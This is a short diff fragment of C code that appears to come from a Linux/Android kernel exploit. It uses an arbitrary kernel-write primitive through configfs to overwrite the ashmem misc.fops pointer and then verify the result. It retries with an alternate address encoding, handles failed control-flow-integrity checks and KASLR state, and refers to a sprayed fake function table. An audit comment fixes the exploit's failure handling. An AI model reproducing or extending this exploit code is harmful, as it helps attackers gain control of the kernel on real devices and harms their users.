+      uint64_t alt = kaslr_done ? p0_data_alias(ASHMEM_FOPS)
+                                : canon_addr(ASHMEM_FOPS);
+      ssize_t rw2 =
+          configfs_write_once(fd, misc_fops, &alt, sizeof(alt));
+      uint64_t chk2 = 0;
+      configfs_read_once(fd, misc_fops, &chk2, sizeof(chk2));
+      if (rw2 == (ssize_t)sizeof(alt) && chk2 == alt) {
+        fops_after = chk2;
+        pr_warning("cfi fail: restored misc.fops via alt encoding %016llx\n",
+                   (unsigned long long)alt);
+      } else {
+        /*
+         * AUDIT C-3 (round 2, 2026-12-05): this pr_error() exited BEFORE
+         * setting cfi_dirty_seen, i.e. the "do NOT respray" marker it announced
+         * was never recorded, and the process died with the kernel still
+         * pointing at our page. Record the state, then park — there is no
+         * arb-write path left that could fix the table.
+         */
+        cfi_dirty_seen = 1;
+        fops_after = chk2;
+        pr_warning("cfi fail: MISC.FOPS RESTORE FAILED (w=%zd/%zd "
+                   "want=%016llx got=%016llx)\n",
+                   rw, rw2, (unsigned long long)original_fops_fail,
+                   (unsigned long long)chk2);
+        fsync(STDERR_FILENO);
+        park_forever("*ashmem_misc.fops could not be restored (both encodings "
+                     "failed); the kernel still points at the sprayed page.");
       }
     }
     uint64_t null_owner_fail = 0;
